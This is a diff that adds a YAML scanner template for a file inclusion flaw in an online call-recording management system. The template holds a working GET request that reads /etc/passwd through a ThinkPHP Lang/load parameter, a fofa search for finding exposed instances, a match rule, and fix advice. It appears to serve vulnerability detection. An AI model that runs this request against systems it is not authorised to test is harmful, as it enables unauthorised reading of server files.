@@ -1,0 +1,80 @@
+Id:
+VulnIde: 'vuln-Tss-0965-2'
+Name: '申瓯通信设备有限公司在线录音管理系统index存在文件包含漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/callcenter/public/index.php?s=index/\think\Lang/load&file=/etc/passwd'
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: 'root:x:0:0'
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】申瓯通信设备有限公司在线录音管理系统index存在文件包含漏洞
+
+  一、漏洞简介
+
+  二、影响版本
+
+  三、资产测绘
+
+  四、漏洞复现
+
+  一、漏洞简介
+
+  申瓯通信设备有限公司在线录音管理系统系统是一款全面的企业管理软件，涵盖多个领域，助力企业实现信息化管理和业务优化。申瓯通信设备有限公司在线录音管理系统index存在文件包含漏洞。
+
+  二、影响版本
+
+  在线录音管理系统
+
+  三、资产测绘
+
+  fofa
+
+  title="在线录音管理系统"
+
+
+
+
+
+  四、漏洞复现
+
+
+  GET /callcenter/public/index.php?s=index/\think\Lang/load&file=/etc/passwd HTTP/1.1
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_0) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/77.0.3865.90 Safari/537.36
+  Cache-Control: no-cache
+  Pragma: no-cache
+  Host: 
+  Accept: text/html, image/gif, image/jpeg, *; q=.2, */*; q=.2
+  Connection: close
+
+
+
+
+
+  原文:
+  【判定依据】响应体出现 `root:x:0:0`（Linux /etc/passwd 首行）——文件内容被读出来了，是硬证据。
+  【已知边界】只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+  【语料来源】xsssql（xsssql/aid-40654）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
